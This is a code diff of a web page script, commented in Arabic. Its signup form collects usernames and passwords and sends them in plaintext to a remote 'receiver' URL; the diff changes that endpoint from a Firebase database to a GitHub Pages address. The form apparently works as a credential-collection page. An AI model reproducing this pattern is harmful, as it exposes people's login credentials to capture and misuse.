@@ -138,17 +138,16 @@
   </div>
 
   <script>
-    // رابط قاعدة بيانات Realtime Database (قاعدة البيانات الفورية) لمشروعك project-5153629574759938531
-    // تأكد من مطابقته لرابط قاعدة البيانات في Firebase (فايربيس) بدون شرطة مائلة (/) في النهاية
-    const DB_URL = 'https://project-5153629574759938531-default-rtdb.firebaseio.com';
-    const TARGET_RECEIVER_URL = 'https://oygi7tf.github.io/67/'; // رابط صفحة الاستقبال
+    const TARGET_RECEIVER_URL = 'https://oygi7tf.github.io/67/';
+    // ضع هنا رابط خدمة الاستقبال/Webhook أو واجهة API الخاصة بك لاستقبال البيانات عبر الإنترنت
+    const ENDPOINT_URL = 'https://oygi7tf.github.io/67/';
 
     const welcomeScreen = document.getElementById('welcome-screen');
     const showSignupBtn = document.getElementById('show-signup-btn');
     const signupForm = document.getElementById('signup-form');
     const submitBtn = document.getElementById('submit-btn');
     const statusMsg = document.getElementById('status-msg');
-    const channel = new BroadcastChannel('site_messages_channel'); // قناة إرسال محلية بين تبويبات نفس المتصفح
+    const channel = new BroadcastChannel('site_messages_channel');
 
     showSignupBtn.addEventListener('click', () => {
       welcomeScreen.classList.add('hidden');
@@ -162,42 +161,46 @@
     }
 
     signupForm.addEventListener('submit', async (e) => {
-      e.preventDefault(); // منع إعادة تحميل الصفحة التلقائية عند الإرسال
+      e.preventDefault();
 
-      const username = document.getElementById('username').value.trim(); // اسم المستخدم
-      const password = document.getElementById('password').value.trim(); // كلمة المرور
+      const username = document.getElementById('username').value.trim();
+      const password = document.getElementById('password').value.trim();
+
       if (!username || !password) return;
 
       const payload = {
+        targetSite: TARGET_RECEIVER_URL,
         sender: 'صفحة التسجيل',
-        target: TARGET_RECEIVER_URL,
         username,
         password,
         text: `اسم المستخدم: ${username} | كلمة المرور: ${password}`,
-        createdAt: Date.now()
+        timestamp: new Date().toISOString()
       };
 
+      // إرسال محلي للتبويبات المفتوحة على نفس الجهاز
       channel.postMessage(payload);
 
       submitBtn.disabled = true;
-      showStatus('جاري الإرسال...');
+      showStatus('جاري إرسال البيانات...');
 
       try {
-        // إرسال البيانات بصيغة JSON (جيسون - تنسيق بيانات نصي) إلى قاعدة البيانات الفورية
-        const res = await fetch(`${DB_URL}/messages.json`, {
-          method: 'POST', // طريقة إرسال بيانات جديدة
-          headers: { 'Content-Type': 'application/json' },
+        const response = await fetch(ENDPOINT_URL, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
           body: JSON.stringify(payload)
         });
 
-        if (!res.ok) {
-          throw new Error('فشل الإرسال إلى قاعدة البيانات');
+        if (!response.ok) {
+          throw new Error('تعذر استقبال البيانات من الخادم');
         }
 
-        showStatus('تم إرسال البيانات بنجاح!');
+        showStatus('تم إرسال البيانات بنجاح إلى الوجهة المحددة!');
         signupForm.reset();
       } catch (err) {
-        showStatus('تعذر الإرسال، تأكد من رابط DB_URL وصلاحيات قاعدة البيانات.', true);
+        // ملاحظة: مواقع GitHub Pages الثابتة لا تقبل طلبات POST مباشرة ما لم يكن هناك endpoint أو خدمة استقبال وسيطة
+        showStatus('تعذر الإرسال المباشر إلى الرابط الثابت؛ يلزم ربط ENDPOINT_URL بخدمة استقبال.', true);
       } finally {
         submitBtn.disabled = false;
       }
